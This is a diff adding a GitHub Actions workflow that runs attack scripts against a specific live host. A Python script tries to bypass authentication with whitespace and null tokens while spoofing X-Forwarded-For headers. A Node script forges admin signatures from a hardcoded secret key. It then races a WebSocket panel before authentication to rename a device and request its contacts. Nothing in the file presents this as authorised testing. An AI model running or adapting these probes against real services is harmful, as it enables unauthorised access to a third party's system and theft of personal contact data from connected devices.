@@ -1,0 +1,53 @@
+name: tokenpad
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: whitespace token bypass and WebSocket pre-auth command race
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3
+          urllib3.disable_warnings(); A='https://wss.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}; ep=A+'/api/EaodAllDevices.php'
+          vals=[' ','  ','   ','\t','\n','\r','\r\n','\x00','\u00a0','\u200b','0 ','00',' 0','%20','%00',' '*32,'0'*32,1.0,1e309]
+          for i,v in enumerate(vals):
+            try:
+              r=requests.post(ep,json={'token':v,'page':1,'pageSize':1},headers={**H,'X-Forwarded-For':f'198.51.100.{i+1}'},timeout=12,verify=False)
+              print('PAD',i,repr(v),r.status_code,len(r.content),repr(r.text[:600]),flush=True)
+            except Exception as e: print('PADERR',i,repr(e),flush=True)
+          for i,v in enumerate([' ','  ','   ','0 ','00',' 0',' '*32,'0'*32]):
+            try:
+              r=requests.post(ep,json={'page':1,'pageSize':1},headers={**H,'Authorization':'Bearer '+v,'X-Forwarded-For':f'203.0.113.{i+1}'},timeout=12,verify=False)
+              print('HPAD',i,repr(v),r.status_code,len(r.content),repr(r.text[:600]),flush=True)
+            except Exception as e: print('HPADERR',i,repr(e),flush=True)
+          # Try NUL-containing raw JSON strings and unusual encodings
+          for raw in ['{"token":"\\u0000","page":1,"pageSize":1}','{"token":"\\u0020","page":1,"pageSize":1}','{"token":"\\u00a0","page":1,"pageSize":1}']:
+            try:
+              r=requests.post(ep,data=raw,headers={**H,'Content-Type':'application/json'},timeout=12,verify=False)
+              print('RAW',raw,r.status_code,len(r.content),repr(r.text[:600]),flush=True)
+            except Exception as e: print('RAWERR',raw,repr(e),flush=True)
+          PY
+          node - <<'JS'
+          const KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M',PID='2026122800000003';
+          function sig(e){const n=e+':'+KEY;let r=0,s=1;for(let o=0;o<n.length;o++){const c=n.charCodeAt(o);r=(r+c*(o+1))%999999937;s=s*(c%97+1)%999999929}const i=(r*1e6+s%1e6).toString();return btoa(e+'.'+i).replace(/=/g,'')}
+          const ts=Math.floor(Date.now()/1000),sg=sig(ts),sleep=ms=>new Promise(r=>setTimeout(r,ms));
+          function conn(name){return new Promise((res,rej)=>{const ws=new WebSocket('wss://wss.aipopo.click/api/ws/');ws.onopen=()=>res(ws);ws.onmessage=e=>console.log('WS',name,String(e.data).slice(0,3000));ws.onerror=e=>console.log('WSERR',name,String(e.message||e));setTimeout(()=>rej(new Error('timeout')),5000)})}
+          (async()=>{
+            const dev=await conn('device');
+            dev.send(JSON.stringify({itype:'Slr_client',pid:PID,subc:'ping',msg:`phone_id=${PID}&phone_name=raceprobe`}));
+            await sleep(250);
+            console.log('CASE immediate-panel-before-join');
+            const p1=await conn('panel1');
+            p1.send(JSON.stringify({itype:'slr_panelsend',subc:'rename',pid:PID,nam:'race-proof'}));
+            p1.send(JSON.stringify({itype:'slr_panelsend',subc:'Contacts',pid:PID}));
+            await sleep(1800);
+            console.log('CASE join-with-signature-no-token');
+            const p2=await conn('panel2');
+            p2.send(JSON.stringify({itype:'slr_panel',subc:'join',pid:PID,usercheck:'admin',timestamp:ts,signature:sg}));
+            p2.send(JSON.stringify({itype:'slr_panelsend',subc:'rename',pid:PID,nam:'race-proof-2'}));
+            p2.send(JSON.stringify({itype:'slr_panelsend',subc:'Contacts',pid:PID}));
+            await sleep(1800);
+            dev.close();p1.close();p2.close();process.exit(0);
+          })().catch(e=>{console.error('FATAL',e);process.exit(1)});
+          JS
